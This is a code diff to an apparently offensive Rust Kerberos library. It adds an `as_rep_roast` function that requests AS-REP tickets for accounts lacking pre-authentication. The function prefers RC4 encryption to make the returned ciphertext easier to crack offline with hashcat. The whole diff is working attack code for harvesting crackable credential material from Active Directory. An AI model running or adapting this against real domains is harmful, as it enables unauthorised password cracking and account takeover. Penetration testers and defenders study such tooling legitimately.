@@ -145,6 +145,30 @@ fn fresh_nonce() -> u32 {
     u32::from_be_bytes(b) & 0x7fff_ffff
 }
 
+/// AS-REP roast a `DONT_REQ_PREAUTH` account: send a bare (pre-auth-less) AS-REQ advertising RC4
+/// then AES, and return the AS-REP enc-part `(etype, cipher)` — the material encrypted with the
+/// user's long-term key, for offline cracking. We never decrypt it, so advertising RC4 (etype 23,
+/// which the crypto core does not implement) is fine and preferred (hashcat mode 18200). Returns a
+/// [`KrbError::Kdc`] with code 25 if the account actually requires pre-auth.
+pub fn as_rep_roast(
+    kdc_host: &str,
+    realm: &str,
+    username: &str,
+) -> Result<(i32, Vec<u8>), KrbError> {
+    let realm = realm.to_uppercase();
+    let nonce = fresh_nonce();
+    // RC4 (23) first for crackability, then the AES etypes the account is likely to have.
+    let req = messages::build_asrep_roast_req(&realm, username, nonce, &[23, 18, 17]);
+    let resp = kdc_exchange(kdc_host, &req)?;
+    match parse_as_response(&resp)? {
+        AsResponse::Rep(r) => Ok((r.enc_part.etype, r.enc_part.cipher)),
+        AsResponse::Error(e) => Err(KrbError::Kdc {
+            code: e.code,
+            text: e.text,
+        }),
+    }
+}
+
 /// Use a TGT to obtain a service ticket for `service` (e.g. `["cifs", "host.realm"]`) from the KDC.
 pub fn get_service_ticket(
     kdc_host: &str,
